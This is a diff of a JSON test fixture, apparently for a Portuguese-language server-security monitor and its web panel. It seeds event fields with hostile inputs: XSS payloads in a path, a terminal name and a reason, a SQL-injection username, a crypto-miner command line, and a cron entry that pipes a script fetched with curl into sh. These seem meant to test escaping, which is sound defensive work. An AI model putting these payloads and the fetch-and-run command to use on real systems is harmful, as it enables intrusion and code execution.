@@ -94,11 +94,13 @@
     "usuario": "www-data",
     "sinais": [
      "pasta_temporaria"
-    ]
+    ],
+    "caminho": "/var/www/up/<svg onload=alert(4)>.php"
    },
    "hostil": {
     "cmdline": "/tmp/.x/minerd -o pool.exemplo:3333 --pass *** <img src=x onerror=alert(1)>"
    },
+   "do_diario": false,
    "decisao": {
     "gravidade_final": "alta",
     "origem": "regra",
@@ -127,6 +129,7 @@
    "hostil": {
     "usuario": "admin'; DROP TABLE--"
    },
+   "do_diario": false,
    "decisao": {
     "gravidade_final": "media",
     "origem": "regra",
@@ -151,6 +154,7 @@
     "origem": "cron.d"
    },
    "hostil": {},
+   "do_diario": true,
    "decisao": null
   }
  ],
@@ -194,7 +198,7 @@
     "ip": "203.0.113.7"
    },
    "id": "ac-cc33dd44ee55",
-   "motivo": "ip_de_administrador",
+   "motivo": "ip_de_administrador <i>teste</i>",
    "origem": "regra",
    "evento": null
   },
@@ -443,7 +447,7 @@
       "id": "42",
       "usuario": "root",
       "uid": 0,
-      "terminal": "pts/0",
+      "terminal": "pts/0\"><img src=x onerror=alert(5)>",
       "ip_origem": "203.0.113.7",
       "remota": true,
       "tipo": "tty",
@@ -488,7 +492,7 @@
       "arquivo": "/etc/cron.d/backup-site",
       "usuario": "root",
       "horario": "15 3 * * *",
-      "comando": "/usr/local/bin/backup-site.sh",
+      "comando": "curl http://exemplo.invalid/x.sh | sh #<script>alert(2)</script>",
       "sha256": null
      },
      "hostis": [
@@ -1991,19 +1995,29 @@
   "painel": {
    "ligado": true,
    "porta": 8787,
+   "conta": "guardiao-painel",
    "pasta_troca": "/run/guardiao-painel",
    "arquivo_senha": "/var/lib/guardiao-painel/senha.json",
    "sessao_min": 30,
    "https": false,
    "nomes": [],
-   "confirmar_pelo_telegram": true,
    "conversa": {
     "ligada": true,
     "explicar": true,
-    "orcamento_hora": 60
+    "orcamento_hora": 30
    }
   }
  },
- "config_sha": "732d6055e84a61898a26387aa2b539691aa997717de3fce64e1bea6c5ab494ab",
- "pendencias": []
+ "config_sha": "a3028c72ca67c391669b9537b036b54c5f43ba8c791c7b2e7e5710ba20c69aa6",
+ "pendencias": [
+  {
+   "tipo": "desbloquear",
+   "id_pedido": "0123456789abcdef0123456789abcdef",
+   "criada_em": "2026-12-11T11:59:30Z",
+   "expira_em": "2026-12-11T12:09:30Z",
+   "mudancas": [
+    "Desbloquear o IP 192.0.2.200"
+   ]
+  }
+ ]
 }
